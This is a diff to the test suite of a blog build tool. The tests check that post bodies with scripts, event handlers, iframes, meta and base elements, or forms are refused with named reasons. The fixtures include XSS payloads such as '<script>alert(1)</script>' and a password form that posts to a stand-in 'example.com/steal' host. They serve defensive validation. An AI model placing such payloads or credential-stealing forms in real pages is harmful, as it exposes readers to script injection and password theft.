@@ -812,23 +812,48 @@ def inline_style_and_script_are_rejected(make) -> None:
     s = make()
     s.drop("styled.md", '<p style="color: red">Red.</p>\n')
     s.drop("styled-poem.md", '<div style="white-space: pre-line; color: red">\nA line\n</div>\n')
-    s.drop("scripted.md", "<script>alert(1)</script>\n")
     s.drop("handler.md", '<p onclick="alert(1)">Words.</p>\n')
     s.drop("hotlinked.md", '<img src="https://example.com/x.png" alt="x">\n')
     s.drop("redirecting.md", '<meta http-equiv="refresh" content="0; url=https://example.com/">\n\nWords.\n')
     s.drop("rebased.md", '<base href="https://example.com/">\n\nWords.\n')
     same(s.run(), 1, "exit code")
     for name, part in [("styled", "inline style attribute on <p>"), ("styled-poem", "inline style attribute on <div>"),
-                       ("scripted", "inline script"), ("handler", "inline event handler onclick"),
+                       ("handler", "inline event handler onclick"),
                        ("hotlinked", "loads https://example.com/x.png, and img-src allows only 'self' data:")]:
         reason = s.reasons(name + ".md")
         assert reason.startswith(f"build: content/posts/{name}.md: blog/{name}.html would be blocked by the content policy") \
             and part in reason, f"{name}: {reason!r}"
-    for name, part in [("redirecting", '<meta http-equiv="refresh">'), ("rebased", "<base>")]:
+    for name, part in [("redirecting", "<meta> element"), ("rebased", "<base> element")]:
         reason = s.reasons(name + ".md")
-        assert reason.startswith(f"build: content/posts/{name}.md: blog/{name}.html would send the reader elsewhere by itself") \
-            and part in reason, f"{name}: {reason!r}"
+        assert reason.startswith(f"build: content/posts/{name}.md: the body has a ") and part in reason, f"{name}: {reason!r}"
     same(s.commits(), 1, "commits on master")
+
+
+def only_the_template_writes_scripts_and_a_post_has_no_form(make) -> None:
+    """A script of any type, a frame, a form and a form control in an essay are refused, each with a reason
+    that names the element. A JSON-LD block that names Konrad Odell as the author of a Bridge-2 essay, and a
+    form that posts a password to another host, were published before."""
+    s = make()
+    bodies = {
+        "json-ld": '<script type="application/ld+json">{"@context":"https://schema.org","@type":"Article","author":'
+                   '{"@type":"Person","name":"Konrad Odell"}}</script>\n',
+        "plain-script": "<script>alert(1)</script>\n",
+        "script-file": '<script src="/blog/script-file/x.png"></script>\n',
+        "password-form": '<form action="https://example.com/steal" method="post"><input name="password" type="password">'
+                         "<button>Sign in</button></form>\n",
+        "frame": '<iframe src="/" title="x"></iframe>\n',
+        "head-element": '<meta name="robots" content="noindex">\n\nWords.\n',
+    }
+    for name, body in bodies.items():
+        s.drop(f"{name}.md", body)
+    s.drop("only-about-them.md", "A paragraph about the `<script>` element and the `<form>` element, written as text.\n", title="Only About Them")
+    same(s.run(), 1, "exit code")
+    for name, element in [("json-ld", "script"), ("plain-script", "script"), ("script-file", "script"), ("password-form", "form"),
+                          ("frame", "iframe"), ("head-element", "meta")]:
+        reason = s.reasons(name + ".md")
+        assert f"build: content/posts/{name}.md: the body has a <{element}> element" in reason, f"{name}: {reason!r}"
+        assert s.on_master(f"content/posts/{name}.md") is None
+    assert s.on_master("content/posts/only-about-them.md") is not None, s.reasons("only-about-them.md")
 
 
 def images_go_with_the_essay_and_only_images(make) -> None:
@@ -1661,6 +1686,7 @@ BRIDGE_2_CHECKS: list[Callable] = [
     poem_wrapper_becomes_the_poem_class,
     a_table_with_an_aligned_column_is_published,
     inline_style_and_script_are_rejected,
+    only_the_template_writes_scripts_and_a_post_has_no_form,
     images_go_with_the_essay_and_only_images,
     what_git_ignores_is_still_committed,
     the_commit_is_the_tree_that_was_checked,
